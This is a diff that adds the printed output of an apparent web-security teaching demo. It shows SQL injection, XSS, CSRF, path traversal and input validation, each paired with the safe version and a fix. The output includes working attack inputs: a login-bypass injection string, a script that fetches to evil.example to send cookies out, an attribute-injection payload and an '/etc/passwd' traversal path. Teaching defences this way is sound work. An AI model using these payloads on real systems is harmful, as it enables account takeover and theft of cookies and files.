@@ -1,0 +1,28 @@
+== 1. SQL injection ==
+Vulnerable query, normal login (bob, bobpw): [('bob', 'user')]
+Vulnerable query, input "alice' --" with any password: [('alice', 'admin')]   <- logged in as admin without the password
+Parameterised query, same input: []
+UNION injection against a string-built query leaks another table: [('launch code 0000',)]
+Fix: always use parameterised queries; never build SQL with string formatting. Also give the database account least privilege.
+
+== 2. Cross-site scripting (XSS) ==
+Unescaped output:  <p><script>fetch("//evil.example/?c="+document.cookie)</script></p>
+Escaped output:    <p>&lt;script&gt;fetch(&quot;//evil.example/?c=&quot;+document.cookie)&lt;/script&gt;</p>
+Attribute context needs quotes escaped too: &quot; onmouseover=&quot;alert(1)
+Fix: escape on output for the right context; set a Content-Security-Policy; mark session cookies HttpOnly and Secure.
+
+== 3. Cross-site request forgery (CSRF) tokens ==
+Form submitted with the right token: True; with no token (forged cross-site request): False; token from another session: False
+Fix: per-session CSRF tokens plus SameSite cookies.
+
+== 4. Path traversal ==
+request 'report.pdf'       vulnerable resolves to /srv/files/report.pdf  safe resolves to /srv/files/report.pdf
+request '../../etc/passwd' vulnerable resolves to /etc/passwd            safe resolves to None
+
+== 5. Input validation (allow lists) ==
+username  'lamia_01' -> ok, 'a' -> rejected, 'bob; DROP TABLE users' -> rejected
+bd mobile '01712345678' -> ok, '12345' -> rejected, '+8801712345678' -> ok
+
+== 6. Security headers checklist ==
+A response with only Content-Type set is missing: ['Strict-Transport-Security', 'Content-Security-Policy', 'X-Content-Type-Options', 'X-Frame-Options', 'Referrer-Policy']
+A response with the recommended set is missing: []
